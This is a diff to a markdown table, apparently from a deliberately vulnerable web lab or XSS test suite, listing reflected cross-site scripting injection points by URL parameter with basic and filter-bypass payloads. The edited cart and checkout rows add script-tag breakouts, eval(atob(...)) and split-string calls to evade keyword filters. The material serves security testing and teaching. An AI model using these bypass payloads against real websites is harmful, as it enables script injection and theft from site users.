@@ -10,9 +10,9 @@ curl**.
 |----|----------|--------------|-----|------|------|
 | search | reflected | Product search (header bar) | `/search?q=` | `<img src=x onerror=alert(1)>` | `srcdoc` + encoded call |
 | login | reflected | Login username | `/login?user=` | attribute-break + handler | attribute-break + `srcdoc` |
-| cart | reflected | Cart add line (JS string) | `/cart?item=` | `";alert(1);//` | `";eval(atob('…'))//` |
+| cart | reflected | Cart add line (JS string) | `/cart?item=` | `</script><img src=x onerror=confirm(1)>` | `</script x><img src=x onerror=eval(atob('…'))>` |
 | news | reflected | News search | `/news?q=` | handler vector | slash-glued handler (`confirm`) |
-| checkout | reflected | Gift note (JS string) | `/checkout?gift=` | `';alert(1);//` | `';eval(atob('…'))//` |
+| checkout | reflected | Gift note (JS string) | `/checkout?gift=` | `';confirm(1);//` | `';window["ale"+"rt"](1)//` |
 | about | reflected | Referral code (unquoted attr) | `/about?ref=` | `x>` + handler vector | `x>` + `srcdoc` |
 | contact | reflected | Contact preview | `/contact?msg=` | tag/handler vector | `srcdoc` + encoded call |
 | productimg | reflected | Product image CDN (`image_ids`) | `/product/3?image_ids=` | `x" onload="alert(1)" x="` | `x"/>` + `srcdoc` |
